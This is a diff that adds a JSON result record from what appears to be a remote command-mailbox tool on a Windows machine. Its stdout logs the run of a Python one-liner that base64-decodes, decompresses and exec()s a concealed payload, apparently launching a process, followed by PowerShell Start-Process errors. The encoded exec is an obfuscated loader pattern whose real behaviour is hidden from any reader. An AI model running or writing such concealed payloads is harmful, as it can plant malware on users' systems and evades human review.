@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261205-pha-047",
+  "replyTo": "task-20261205-pha-047",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-10T10:25:09.057912+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJydUl1v2jAUfc+vsKxKgMARg3bSmHhg0HVMbEQkFZqaCrmJB96CbV3frGS/fjfho9JepvXJ9r3nfpzjo/fOAjJfPjmwmfK+x1DvVRB9Y2MGfDpK770CnzpZ7aVJJ87NJMp0YTNZpBHYLci9T6MKd9acjuGb69Q1t1AdFA/i6WoeJed2NOaHytCnE4Oaqn9prNgH+Vsbm0blU6H9TsRY5tqmgIeb/ru+kE6n3mlTuo2TgEbB5prioat4sFjenTt/JoQXX1Su5QneoAq75cHtavVvpALgQRQTqt26cnTESONEdBSGiY+6UJHEHeMt1mWkUJe1OBMT2JZ7ZXChPVKgzp0od5unWFv4qc12poGIW6jY63WgcStau25Ey5lcQr4s0ZV43KnmeFzqb9QtgIUj6KTFEbfWJrfPMVaFYp90nivDRCS9T3ZQvmdr0KjEaUKbR/PZiFPhlQvneafVCYBEerFOCKVpP3Bnn8kxO1UUvMfFV0v6fSfl6sfU7slFOe9F8WOPZdJhCWpjm/7jBEpF7lOHy5WMSLnx234ncKANtvlqynsMQlBUaDKbq0tmeZ80KY851VzCRPYcpu99EMN+f/TYCerWoS+Ucu0BdYfBa4nwO4X0MkgGIEG7pGy3/vNE6oINbphohJ9kqK1hMVUbLKoaT65T/D9EGL6IQDOSyXwxqokNLoT/AMZDQOo=')).decode())\nRC 0\nOUT PID:\n\nERR ta\\Local\\Programs\\ ...\n+      ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~\n    + CategoryInfo          : InvalidOperation: (:) [Start-Process], DirectoryNotFoundException\n    + FullyQualifiedErrorId : DirectoryNotFoundException,Microsoft.PowerShell.Commands.StartProcessCommand\n \n\nLOGTAIL: \n",
+    "stderr": "<string>:6: SyntaxWarning: \"\\p\" is an invalid escape sequence. Such sequences will not work in the future. Did you mean \"\\\\p\"? A raw string is also an option.\n",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261210-135509.log",
+    "duration_ms": 23047,
+    "success": true
+  }
+}
